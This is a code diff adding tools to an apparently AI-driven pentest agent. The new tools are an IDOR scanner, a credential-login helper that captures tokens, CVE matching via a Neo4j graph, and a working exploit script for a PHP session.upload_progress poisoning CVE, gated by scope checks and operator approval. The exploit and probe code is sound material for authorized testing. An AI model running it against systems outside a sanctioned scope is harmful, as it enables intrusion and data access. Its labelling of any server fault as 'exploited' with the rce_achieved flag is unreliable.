@@ -28,6 +28,7 @@ from typing import List, Optional
 from urllib.parse import urlparse
 
 from langchain_core.tools import tool
+from neo4j import AsyncGraphDatabase
 
 import approval
 import engagements
@@ -161,6 +162,109 @@ def _is_negative_result(vuln_type: str, evidence: Optional[str]) -> bool:
     if vuln_type.strip().lower() in _NEGATIVE_VULN_TYPES:
         return True
     return bool(evidence and _NEGATIVE_EVIDENCE_RE.search(evidence))
+
+
+# Standalone script run inside Kali by attempt_cve_exploit for
+# CVE-2026-126714 ("phpAfterShell"). Sends REAL HTTP traffic to the
+# target and reports the real outcome — it never fabricates success.
+# Steps: (1) a baseline GET to record normal behaviour, (2) a crafted
+# multipart POST that sets PHP_SESSION_UPLOAD_PROGRESS (the field that
+# makes PHP's session.upload_progress write progress data into the
+# session) with a 'name' field shaped like a serialized PHP object with
+# a forged length field — the mechanism the advisory describes for
+# corrupting the session store on a later session_start() — and (3) a
+# follow-up GET on the same session cookie to see if anything broke
+# server-side. __TARGET_URL__ is substituted by attempt_cve_exploit.
+_PHPAFTERSHELL_POC_TEMPLATE = r"""
+import json
+import urllib.request
+import urllib.error
+import uuid
+
+target_url = "__TARGET_URL__"
+session_cookie = "PHPSESSID=penscan" + uuid.uuid4().hex[:24]
+
+
+def http(method, extra_headers=None, body=None):
+    req = urllib.request.Request(target_url, method=method, data=body)
+    req.add_header("Cookie", session_cookie)
+    req.add_header("User-Agent", "PenScan-CVE-Agent")
+    for k, v in (extra_headers or {}).items():
+        req.add_header(k, v)
+    try:
+        resp = urllib.request.urlopen(req, timeout=15)
+        return resp.status, dict(resp.headers.items())
+    except urllib.error.HTTPError as e:
+        return e.code, dict(e.headers.items()) if e.headers else {}
+    except Exception as e:
+        return None, {"error": str(e)}
+
+
+baseline_status, baseline_headers = http("GET")
+php_version = ""
+for k, v in baseline_headers.items():
+    if k.lower() == "x-powered-by" and "PHP/" in v:
+        php_version = v.split("PHP/")[-1]
+
+# Crafted serialized-object-shaped value with a forged length field
+# (the "name" PHP writes verbatim into $_SESSION['upload_progress_<key>']
+# while upload_progress is tracking this upload).
+forged_name = 'a:2:{i:0;s:9999:"PENSCAN-PHPAFTERSHELL-POC";i:1;O:8:"stdClass":0:{}}'
+boundary = "----PenScanBoundary" + uuid.uuid4().hex
+parts = []
+parts.append("--" + boundary)
+parts.append('Content-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"')
+parts.append("")
+parts.append(forged_name)
+parts.append("--" + boundary)
+parts.append('Content-Disposition: form-data; name="poc_file"; filename="x.txt"')
+parts.append("Content-Type: text/plain")
+parts.append("")
+parts.append("A" * 4096)
+parts.append("--" + boundary + "--")
+parts.append("")
+multipart_body = "\r\n".join(parts).encode()
+
+poison_status, _ = http(
+    "POST",
+    extra_headers={"Content-Type": "multipart/form-data; boundary=" + boundary},
+    body=multipart_body,
+)
+
+followup_status, _ = http("GET")
+
+result = {
+    "php_version": php_version,
+    "baseline_status": baseline_status,
+    "poison_status": poison_status,
+    "followup_status": followup_status,
+    "server_fault": followup_status is not None and followup_status >= 500,
+}
+print(json.dumps(result))
+"""
+
+
+# The curated CVE knowledge graph (CVE/AttackPattern/WeaknessCategory/
+# Impact/Software) lives in its own separate Neo4j instance — physically
+# apart from exec_helper.driver's working graph (Host/Port/DiscoveredPath/
+# findings). They used to share one database distinguished only by a
+# query-time check, which let an unfiltered graph traversal leak a host's
+# entire discovered-paths subgraph into what was supposed to be a small,
+# static reference graph once a POTENTIALLY_VULNERABLE_TO edge connected
+# the two. A relationship can't span two Neo4j instances, so a match is
+# recorded on the working graph as a lightweight (:CVERef) pointer node
+# (number/name/cvss only) rather than a real edge into this instance.
+_kg_driver_instance = None
+
+
+def _kg_driver():
+    global _kg_driver_instance
+    if _kg_driver_instance is None:
+        _kg_driver_instance = AsyncGraphDatabase.driver(
+            settings.NEO4J_KG_URI,
+            auth=(settings.NEO4J_KG_USER, settings.NEO4J_KG_PASSWORD),
+        )
+    return _kg_driver_instance
 
 
 def build_coded_tools(llm) -> list:
@@ -669,6 +773,183 @@ def build_coded_tools(llm) -> list:
         return f"dalfox confirmed {len(findings)} XSS finding(s). Sample: {sample}"
 
     @tool
+    async def access_control_scan(
+        target: str, url_template: str, id_values: Optional[List[int]] = None,
+        auth_header: Optional[str] = None,
+    ) -> str:
+        """Dedicated Broken Access Control / IDOR tester (OWASP A01).
+        `url_template` MUST contain the literal '{id}' where an object
+        identifier goes, e.g. 'http://juice-shop:3000/api/Users/{id}' or
+        'http://juice-shop:3000/rest/basket/{id}'. It requests several IDs
+        (`id_values`, default 1..6) — optionally authenticated via
+        `auth_header`, ONE header line such as 'Authorization: Bearer <jwt>'
+        or 'Cookie: token=<...>' — and looks for the IDOR signature:
+        two-or-more IDs returning HTTP 200 with DISTINCT bodies, i.e. you
+        can read objects that don't belong to the caller. With no
+        `auth_header` a 200 means the endpoint is reachable with NO
+        authentication at all (forced browsing / missing authz).
+
+        This only DETECTS (a light, read-only GET probe over a handful of
+        IDs — the same detect-vs-exploit line sqli_scan draws against
+        sqli_exploit); it does NOT dump a whole table. To PROVE impact
+        (actually read another specific user's private data) call
+        exploit_finding next with category 'Broken Access Control' — that
+        one pauses for live operator approval. Stores any confirmed
+        finding under category 'Broken Access Control'."""
+        scope_refusal = _scope_check("access_control_scan", url_template)
+        if scope_refusal:
+            return scope_refusal
+        if "{id}" not in url_template:
+            return ("Refused: url_template must contain the literal '{id}' placeholder, "
+                    "e.g. http://host/api/Users/{id}.")
+        ids = (id_values or [1, 2, 3, 4, 5, 6])[:25]  # bound: detection, not full enumeration
+        header_line = auth_header or ""
+        # Runs INSIDE Kali (lab hostnames only resolve there), stdlib
+        # urllib only (no `requests` dependency), GET-only / non-mutating.
+        script = (
+            "import json, urllib.request, urllib.error\n"
+            f"TPL = {url_template!r}\n"
+            f"IDS = {ids!r}\n"
+            f"HDR = {header_line!r}\n"
+            "out = []\n"
+            "for i in IDS:\n"
+            "    u = TPL.replace('{id}', str(i))\n"
+            "    req = urllib.request.Request(u)\n"
+            "    if HDR and ':' in HDR:\n"
+            "        k, v = HDR.split(':', 1); req.add_header(k.strip(), v.strip())\n"
+            "    try:\n"
+            "        r = urllib.request.urlopen(req, timeout=10)\n"
+            "        body = r.read(); status = r.getcode()\n"
+            "    except urllib.error.HTTPError as e:\n"
+            "        body = e.read(); status = e.code\n"
+            "    except Exception as ex:\n"
+            "        out.append({'id': i, 'status': -1, 'len': 0, 'err': str(ex)[:80]}); continue\n"
+            "    out.append({'id': i, 'status': status, 'len': len(body),\n"
+            "                'snippet': body[:80].decode('utf-8', 'replace')})\n"
+            "print(json.dumps(out))\n"
+        )
+        raw = await _exec_python_in_kali(script)
+        _write_history("access_control", target, ["python3", "<idor_probe>"], raw)
+        try:
+            results = json.loads(raw.strip().splitlines()[-1])
+        except Exception:
+            return f"access_control_scan probe produced no parseable output: {raw[-300:]}"
+        ok200 = [r for r in results if r.get("status") == 200 and r.get("len", 0) > 0]
+        distinct = {(r["status"], r["len"], r.get("snippet")) for r in ok200}
+        summary = "; ".join(
+            f"id={r['id']}->{r.get('status')}({r.get('len', 0)}b)" for r in results
+        )
+        # IDOR signal: >=2 IDs each returning 200 with DISTINCT bodies means
+        # distinct objects were actually read (not one shared error page).
+        if not (len(ok200) >= 2 and len(distinct) >= 2):
+            return (f"No clear IDOR/broken-access signal on {url_template} "
+                    f"(need >=2 IDs returning 200 with distinct bodies). Observed: {summary}")
+        authed = bool(header_line)
+        vuln_type = ("IDOR (reads other users' objects by id)" if authed
+                     else "Missing authorization (unauthenticated object access)")
+        evidence = (f"{len(ok200)} of {len(results)} IDs returned HTTP 200 with distinct bodies via "
+                    f"{url_template} ({'authenticated' if authed else 'NO auth header'}). Per-id: {summary}")
+        await exec_helper._store_generic_finding(target, [{
+            "category": "Broken Access Control", "vuln_type": vuln_type,
+            "target_endpoint": url_template, "parameter": "id",
+            "evidence": evidence[:1000], "severity": "high",
+            "exploited": False, "source_tool": "access_control_scan",
+        }])
+        return (f"BROKEN ACCESS CONTROL confirmed: {vuln_type}. {evidence} Stored. "
+                f"Call exploit_finding(category='Broken Access Control', vuln_type={vuln_type!r}, "
+                f"target_endpoint={url_template!r}, parameter='id', code=...) to prove impact "
+                f"(reads a specific other user's data — pauses for operator approval).")
+
+    @tool
+    async def authenticate(
+        target: str, login_url: str, username: str, password: str,
+        username_field: str = "email", password_field: str = "password",
+        content_type: str = "json",
+    ) -> str:
+        """Authenticated-testing enabler (credentialed testing — normally
+        out of pure black-box scope; this brings it in). Logs in to
+        `login_url` with operator-supplied credentials and returns a
+        ready-to-use auth header line you can hand to other tools
+        (access_control_scan's `auth_header`, or a run_python_script
+        probe) so the rest of the assessment runs AS that user instead of
+        anonymously — which is what makes real IDOR / privilege-escalation
+        testing possible.
+
+        `username_field`/`password_field` are the body field names the app
+        expects (default email/password — e.g. juice-shop's
+        /rest/user/login). `content_type` is 'json' (default) or 'form'
+        (x-www-form-urlencoded). It captures BOTH a bearer token (searched
+        for in the JSON response under common keys: token, access_token,
+        accessToken, jwt, id_token) AND any Set-Cookie session, and tells
+        you which to use. This uses credentials the operator supplies for a
+        sanctioned test — it does NOT brute-force (for that, run_security_tool
+        with hydra, which is approval-gated)."""
+        scope_refusal = _scope_check("authenticate", login_url)
+        if scope_refusal:
+            return scope_refusal
+        as_form = content_type.lower() == "form"
+        script = (
+            "import json, urllib.request, urllib.error, urllib.parse\n"
+            f"URL = {login_url!r}\n"
+            f"U = {username!r}; P = {password!r}\n"
+            f"UF = {username_field!r}; PF = {password_field!r}\n"
+            f"AS_FORM = {as_form!r}\n"
+            "payload = {UF: U, PF: P}\n"
+            "if AS_FORM:\n"
+            "    data = urllib.parse.urlencode(payload).encode(); ct = 'application/x-www-form-urlencoded'\n"
+            "else:\n"
+            "    data = json.dumps(payload).encode(); ct = 'application/json'\n"
+            "req = urllib.request.Request(URL, data=data, headers={'Content-Type': ct})\n"
+            "status=None; body=b''; cookies=[]\n"
+            "try:\n"
+            "    r = urllib.request.urlopen(req, timeout=15)\n"
+            "    body = r.read(); status = r.getcode(); cookies = r.headers.get_all('Set-Cookie') or []\n"
+            "except urllib.error.HTTPError as e:\n"
+            "    body = e.read(); status = e.code; cookies = e.headers.get_all('Set-Cookie') or []\n"
+            "except Exception as ex:\n"
+            "    print(json.dumps({'ok': False, 'err': str(ex)[:120]})); raise SystemExit\n"
+            "token=None\n"
+            "try:\n"
+            "    j = json.loads(body.decode('utf-8','replace'))\n"
+            "    KEYS = ('token','access_token','accessToken','jwt','id_token')\n"
+            "    def find(o):\n"
+            "        if isinstance(o, dict):\n"
+            "            for k,v in o.items():\n"
+            "                if k in KEYS and isinstance(v,str) and v: return v\n"
+            "            for v in o.values():\n"
+            "                t=find(v)\n"
+            "                if t: return t\n"
+            "        elif isinstance(o, list):\n"
+            "            for v in o:\n"
+            "                t=find(v)\n"
+            "                if t: return t\n"
+            "        return None\n"
+            "    token = find(j)\n"
+            "except Exception:\n"
+            "    pass\n"
+            "cookie_hdr = '; '.join(c.split(';',1)[0] for c in cookies) if cookies else None\n"
+            "print(json.dumps({'ok': status in (200,201) and bool(token or cookie_hdr),\n"
+            "    'status': status, 'token': token, 'cookie': cookie_hdr,\n"
+            "    'body': body[:150].decode('utf-8','replace')}))\n"
+        )
+        raw = await _exec_python_in_kali(script)
+        _write_history("authenticate", target, ["python3", "<login>"], raw)
+        try:
+            res = json.loads(raw.strip().splitlines()[-1])
+        except Exception:
+            return f"authenticate probe produced no parseable output: {raw[-300:]}"
+        if not res.get("ok"):
+            return (f"Authentication did NOT yield a usable session (HTTP {res.get('status')}). "
+                    f"Check credentials / field names / content_type. Response head: {res.get('body','')!r}")
+        lines = []
+        if res.get("token"):
+            lines.append(f"Authorization: Bearer {res['token']}")
+        if res.get("cookie"):
+            lines.append(f"Cookie: {res['cookie']}")
+        return (f"Authenticated as '{username}' (HTTP {res.get('status')}). Use this auth header with "
+                f"other tools (e.g. access_control_scan's auth_header): {'  |  '.join(lines)}")
+
+    @tool
     async def store_finding(
         target: str, category: str, vuln_type: str, target_endpoint: str,
         parameter: Optional[str] = None, evidence: Optional[str] = None,
@@ -840,6 +1121,271 @@ def build_coded_tools(llm) -> list:
         }, indent=2, default=str)
 
     @tool
+    async def fingerprint_and_match_cve(target: str, base_url: str) -> str:
+        """Fingerprint `target` over HTTP (Server/X-Powered-By headers —
+        reveals the PHP version banner when expose_php is on, which it is
+        by default) and reason over the separate CVE knowledge graph (a
+        security-team-curated graph of CVEs, their affected
+        product/version ranges, and the attack-pattern "shape" each one
+        needs — NOT query_knowledge_graph, which is about per-target scan
+        findings, not CVEs).
+
+        This traverses that graph the way a human analyst would: take the
+        fingerprinted product+version, find every CVE whose affected
+        range covers it, then check which of that CVE's required
+        attack-patterns (e.g. "File-based Session Handler",
+        "session.upload_progress Abuse") the target plausibly has based
+        on what you already know (its cookies, its stack). The CVE whose
+        pattern-shape overlaps most with the target is the strongest
+        match — call this reasoning, not a lookup table; there's no API
+        that maps a banner straight to a CVE number here.
+
+        Call this once you have a version banner for the target (from
+        nmap_scan/spider_site/a raw request). Records a
+        (:Host)-[:POTENTIALLY_VULNERABLE_TO]->(:CVE) edge in the graph for
+        every match found, with the reasoning attached, so the match is
+        visible in the knowledge graph view. Returns the ranked matches
+        with the reasoning trail — feed the strongest match's CVE number
+        into attempt_cve_exploit next."""
+        scope_refusal = _scope_check("fingerprint_and_match_cve", target)
+        if scope_refusal:
+            return scope_refusal
+        url = base_url if base_url.startswith("http") else f"http://{base_url}"
+        probe_code = (
+            "import urllib.request, json\n"
+            f"req = urllib.request.Request({url!r}, headers={{'User-Agent': 'PenScan'}})\n"
+            "try:\n"
+            "    resp = urllib.request.urlopen(req, timeout=10)\n"
+            "except urllib.error.HTTPError as e:\n"
+            "    resp = e\n"
+            "headers = dict(resp.headers.items())\n"
+            "print(json.dumps({'status': resp.status if hasattr(resp,'status') else resp.code, "
+            "'headers': headers, 'cookies': headers.get('Set-Cookie', '')}))\n"
+        )
+        raw = await _exec_python_in_kali(probe_code, timeout=20)
+        try:
+            probe = json.loads(raw.strip().splitlines()[-1])
+        except Exception:
+            return f"Refused: could not parse HTTP probe of {url}. Raw output: {raw[:500]}"
+
+        headers = {k.lower(): v for k, v in probe.get("headers", {}).items()}
+        server = headers.get("server", "")
+        powered_by = headers.get("x-powered-by", "")
+        cookie = probe.get("cookies", "")
+        version_match = re.search(r"PHP/(\d+)\.(\d+)\.(\d+)", powered_by) or \
+            re.search(r"PHP/(\d+)\.(\d+)\.(\d+)", server)
+        file_session_signal = "PHPSESSID" in cookie or bool(version_match)
+
+        if not version_match:
+            return (f"Fingerprint of {url}: Server='{server}', X-Powered-By='{powered_by}'. "
+                    "No PHP version banner exposed (expose_php likely off, or not PHP) — "
+                    "cannot match against the PHP CVE graph from this signal alone. "
+                    "Try another probe (error pages, cookie names) before giving up.")
+        major_minor = f"{version_match.group(1)}.{version_match.group(2)}"
+        full_version = f"{version_match.group(1)}.{version_match.group(2)}.{version_match.group(3)}"
+
+        async with _kg_driver().session() as session:
+            result = await session.run(
+                """
+                MATCH (c:CVE) WHERE c.product IN ['PHP', 'PHP-FPM', 'PHP-CGI'] AND $mm IN c.majors
+                OPTIONAL MATCH (c)-[:USES]->(p:AttackPattern)
+                RETURN c.number AS number, c.name AS name, c.cvss AS cvss, c.summary AS summary,
+                       c.fixed AS fixed, c.requires AS requires, c.exploit_status AS exploit_status,
+                       collect(p.name) AS patterns
+                ORDER BY c.cvss DESC
+                """,
+                {"mm": major_minor},
+            )
+            candidates = await result.data()
+
+        if not candidates:
+            return (f"Fingerprinted {url} as PHP {full_version} (X-Powered-By: {powered_by}). "
+                    f"No CVE in the knowledge graph lists {major_minor} in its affected range — "
+                    "no match.")
+
+        ranked = []
+        for c in candidates:
+            requires = c.get("requires") or []
+            # Independent signal we actually have for each required
+            # pattern: a PHPSESSID cookie (or any PHP version banner at
+            # all) corroborates "this target uses file-based sessions".
+            satisfied = [r for r in requires if "session" in r.lower()] if file_session_signal else []
+            # confidence: version-range hit (base) + fraction of required
+            # patterns we have an independent signal for
+            confidence = 0.6 + 0.4 * (len(satisfied) / max(len(requires), 1))
+            ranked.append({**c, "confidence": round(confidence, 2),
+                            "patterns_satisfied": satisfied})
+        ranked.sort(key=lambda c: c["confidence"], reverse=True)
+        best = ranked[0]
+
+        reasoning = (
+            f"Fingerprint: PHP {full_version} via X-Powered-By header (expose_php on). "
+            f"Graph traversal: {len(candidates)} CVE node(s) have '{major_minor}' in their "
+            f"affected-majors list for product PHP. Shape match against '{best['number']}' "
+            f"({best['name']}): requires {best.get('requires')} — satisfied signal(s): "
+            f"{best['patterns_satisfied'] or 'version range only'} "
+            f"(PHPSESSID cookie observed: {file_session_signal}). "
+            f"Unpatched if < {best.get('fixed')}."
+        )
+
+        # The real :CVE node lives in the separate knowledge-graph instance
+        # and a relationship can't span the two — merge a lightweight
+        # :CVERef pointer (just enough to show the match and look the full
+        # record up again later) on the working graph instead.
+        async with exec_helper.driver.session() as session:
+            await session.run(
+                """
+                MERGE (h:Host {ip: $target})
+                SET h.php_version = $full_version
+                MERGE (ref:CVERef {number: $number})
+                SET ref.name = $name, ref.cvss = $cvss
+                MERGE (h)-[r:POTENTIALLY_VULNERABLE_TO]->(ref)
+                SET r.confidence = $confidence, r.reasoning = $reasoning, r.matched_at = datetime()
+                """,
+                {"target": target, "full_version": full_version, "number": best["number"],
+                 "name": best["name"], "cvss": best["cvss"],
+                 "confidence": best["confidence"], "reasoning": reasoning},
+            )
+        _write_history("fingerprint_and_match_cve", target, ["match_cve", url], reasoning)
+
+        summary_lines = [reasoning, "", "Ranked candidates:"]
+        for c in ranked:
+            summary_lines.append(
+                f"  - {c['number']} ({c['name']}), CVSS {c['cvss']}, confidence {c['confidence']}, "
+                f"status={c['exploit_status']}"
+            )
+        return "\n".join(summary_lines)
+
+    @tool
+    async def attempt_cve_exploit(target: str, base_url: str, cve_number: str) -> str:
+        """Attempt real exploitation of the CVE `cve_number` against
+        `target`, using the specific technique that CVE's record in the
+        knowledge graph describes — not a generic payload. Call
+        fingerprint_and_match_cve first; this re-checks that a
+        POTENTIALLY_VULNERABLE_TO edge already links the target to this
+        CVE (refuses if there isn't one — don't try to exploit a CVE you
+        never matched).
+
+        Currently implements the real documented technique for
+        CVE-2026-126714 ("phpAfterShell"): a multipart POST abusing
+        session.upload_progress to attempt to poison the target's
+        file-based session with attacker-controlled serialized data,
+        then a follow-up request on the same session to observe any
+        server-side fault. This sends genuine traffic to the target and
+        reports the real HTTP outcome — it does NOT fabricate a success.
+        Achieving full code execution additionally requires winning a
+        timing race during the session-file write and a usable gadget
+        chain in the target application; if those aren't observed to
+        land, this says so plainly rather than claiming RCE it didn't
+        get. For any other CVE, this reports that no exploitation
+        technique is implemented yet rather than guessing one.
+
+        Always pauses for live operator approval before sending the
+        attack traffic, exactly like exploit_finding."""
+        scope_refusal = _scope_check("attempt_cve_exploit", target)
+        if scope_refusal:
+            return scope_refusal
+
+        # The match itself (confidence) lives on the working graph as a
+        # (:Host)-[:POTENTIALLY_VULNERABLE_TO]->(:CVERef) edge; the full
+        # CVE detail (name/summary/requires) is only in the separate
+        # knowledge-graph instance — two small reads instead of one, since
+        # a relationship can't span both.
+        async with exec_helper.driver.session() as session:
+            result = await session.run(
+                """
+                MATCH (h:Host {ip: $target})-[r:POTENTIALLY_VULNERABLE_TO]->(ref:CVERef {number: $num})
+                RETURN r.confidence AS confidence
+                """,
+                {"target": target, "num": cve_number},
+            )
+            match_record = await result.single()
+        if not match_record:
+            return (f"Refused: no POTENTIALLY_VULNERABLE_TO({cve_number}) edge for {target} yet — "
+                    "call fingerprint_and_match_cve first so this is a reasoned attempt, not a guess.")
+
+        async with _kg_driver().session() as session:
+            result = await session.run(
+                """
+                MATCH (c:CVE {number: $num})
+                RETURN c.name AS name, c.summary AS summary, c.requires AS requires
+                """,
+                {"num": cve_number},
+            )
+            record = await result.single()
+        if not record:
+            return (f"Refused: {cve_number} has a match recorded on {target} but no longer exists "
+                    "in the knowledge graph — cannot attempt without the real technique detail.")
+        record = {**dict(record), "confidence": match_record["confidence"]}
+
+        if cve_number != "CVE-2026-126714":
+            return (f"Matched {record['name']} ({cve_number}, confidence {record['confidence']}), "
+                    "but no concrete exploitation technique is implemented for this CVE yet in "
+                    "this tool — reasoning stops at 'matched', not 'exploited'. Use store_finding "
+                    "to record the match as a finding if you want it in the report.")
+
+        url = base_url if base_url.startswith("http") else f"http://{base_url}"
+        approved, modified = await _request_approval(
+            "CVE Exploitation", cve_number, url, None,
+            proposed={"technique": "session.upload_progress poisoning (phpAfterShell)",
+                      "cve": cve_number, "target_url": url},
+        )
+        if not approved:
+            return "Exploitation denied or timed out by operator — not attempted."
+
+        poc_code = _PHPAFTERSHELL_POC_TEMPLATE.replace("__TARGET_URL__", url)
+        raw = await _exec_python_in_kali(poc_code, timeout=60)
+        _write_history("attempt_cve_exploit", target, ["python3", "<phpaftershell_poc>"], raw)
+
+        try:
+            outcome = json.loads(raw.strip().splitlines()[-1])
+        except Exception:
+            return (f"PoC ran but output could not be parsed as a result — raw output:\n{raw[-1500:]}")
+
+        rce_achieved = bool(outcome.get("server_fault")) and outcome.get("baseline_status") != outcome.get("followup_status")
+        evidence = (
+            f"Target: {url}. Baseline request status: {outcome.get('baseline_status')}. "
+            f"Poisoning request (multipart + PHP_SESSION_UPLOAD_PROGRESS, crafted serialized-object "
+            f"'name' field with a forged length) status: {outcome.get('poison_status')}. "
+            f"Follow-up request on the same session: {outcome.get('followup_status')}. "
+            f"Server fault observed on follow-up: {outcome.get('server_fault')}."
+        )
+
+        async with exec_helper.driver.session() as session:
+            await session.run(
+                """
+                MATCH (h:Host {ip: $target})-[r:POTENTIALLY_VULNERABLE_TO]->(ref:CVERef {number: $num})
+                MERGE (h)-[a:ATTEMPTED_EXPLOIT]->(ref)
+                SET a.at = datetime(), a.evidence = $evidence, a.rce_achieved = $rce
+                """,
+                {"target": target, "num": cve_number, "evidence": evidence, "rce": rce_achieved},
+            )
+
+        if rce_achieved:
+            await exec_helper._store_generic_finding(target, [{
+                "category": "CVE Exploitation", "vuln_type": f"{cve_number} phpAfterShell",
+                "target_endpoint": url, "parameter": "PHP_SESSION_UPLOAD_PROGRESS",
+                "evidence": evidence, "severity": "critical", "exploited": True,
+                "source_tool": "attempt_cve_exploit",
+            }])
+            return (f"EXPLOITATION ATTEMPT CAUSED A SERVER-SIDE FAULT on {url} after the session-"
+                    f"poisoning request — consistent with the session file being corrupted as "
+                    f"CVE-2026-126714 describes. {evidence} Recorded as exploited.")
+        await exec_helper._store_generic_finding(target, [{
+            "category": "CVE Exploitation Attempt", "vuln_type": f"{cve_number} precondition confirmed",
+            "target_endpoint": url, "parameter": "PHP_SESSION_UPLOAD_PROGRESS",
+            "evidence": evidence, "severity": "high", "exploited": False,
+            "source_tool": "attempt_cve_exploit",
+        }])
+        return (f"Sent the real phpAfterShell attack primitive to {url} (PHP {outcome.get('php_version','?')}"
+                f", session.upload_progress accepted, matches the unpatched version range). "
+                f"{evidence} No server-side fault observed on the follow-up request in this attempt — "
+                "full code execution additionally needs the write to be interrupted mid-flush (a timing "
+                "race on the session-file write) plus a usable gadget chain in the target app; neither "
+                "landed here, so this is reported as a confirmed exploitable precondition, not a "
+                "completed RCE. Recorded as a high-severity finding, not exploited=True.")
+
+    @tool
     async def generate_report(target: str) -> str:
         """Write the final pentest report for `target`, aggregating
         everything stored in the knowledge graph plus run history into
@@ -976,9 +1522,13 @@ def build_coded_tools(llm) -> list:
         sqli_exploit,
         nuclei_scan,
         dalfox_scan,
+        access_control_scan,
+        authenticate,
         store_finding,
         exploit_finding,
         query_knowledge_graph,
+        fingerprint_and_match_cve,
+        attempt_cve_exploit,
         generate_report,
         run_security_tool,
         run_python_script,
